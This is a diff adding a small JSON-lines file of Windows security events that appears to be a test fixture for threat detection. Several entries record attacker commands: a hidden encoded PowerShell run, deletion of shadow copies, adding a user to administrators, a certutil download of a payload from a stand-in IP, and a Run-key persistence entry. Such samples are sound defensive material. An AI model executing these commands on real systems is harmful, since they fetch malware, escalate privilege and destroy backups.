@@ -1,0 +1,8 @@
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -w hidden -encodedcommand SQBFAFgA", "User": "SYSTEM"}
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "notepad.exe notes.txt", "User": "analyst"}
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin delete shadows /all /quiet", "User": "SYSTEM"}
+{"EventID": 4625, "User": "svc-backup", "IpAddress": "203.0.113.9"}
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\net.exe", "CommandLine": "net localgroup administrators jdoe /add", "User": "jdoe"}
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\rundll32.exe", "CommandLine": "rundll32 C:\\Users\\jdoe\\AppData\\Local\\Temp\\update.dll,Start", "User": "jdoe"}
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -f https://203.0.113.9/payload.exe C:\\Users\\Public\\p.exe", "User": "jdoe"}
+{"EventID": 4688, "Image": "C:\\Windows\\System32\\reg.exe", "CommandLine": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d C:\\Users\\jdoe\\AppData\\Local\\Temp\\p.exe", "User": "jdoe"}
